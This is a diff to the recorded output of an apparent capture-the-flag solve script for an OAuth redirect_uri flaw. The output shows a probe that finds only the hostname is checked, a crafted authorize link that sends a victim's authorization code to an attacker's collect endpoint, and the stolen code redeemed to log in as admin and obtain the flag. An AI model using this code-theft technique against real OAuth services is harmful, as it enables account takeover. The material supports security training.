@@ -124,12 +124,12 @@ done(find_flag(r.text))
 $ python3 solves/s37_oauth.py
 [*] Probe redirect_uri validation with OUR OWN provider account (player)
     http://evil.example/cb           -> 400 redirect_uri not allowed
-    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=0pVF9YCKKr5Zvfjw&state=
-    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=uVL7EwPkjgcbJfmI&state=
+    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=48FCsyZ_isrN6L0a&state=
+    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=yQxpMQTIZuo1YbRb&state=
 [*] Hostname 'localhost' is all that's checked: port and path are free -> our server is allowed
     malicious link: http://localhost:5000/oauth/provider/authorize?client_id=shop&redirect_uri=http%3A%2F%2Flocalhost%3A5001%2Fcollect&state=x
     bot: {'bot': 'visited'}
-    leaked: {'args': {'code': '-qXt0XgLEXKDvHwS', 'state': 'x'}, 'body': '', 'path': '/collect?code=-qXt0XgLEXKDvHwS&state=x'}
+    leaked: {'args': {'code': 'k0lTWrMptPoDB30_', 'state': 'x'}, 'body': '', 'path': '/collect?code=k0lTWrMptPoDB30_&state=x'}
 [*] Redeem the stolen code at the legitimate client callback
     callback: logged in to client as admin
     me: {'billing_token': 'FLAG{redirect_uri_host_check_only}', 'user': 'admin'}
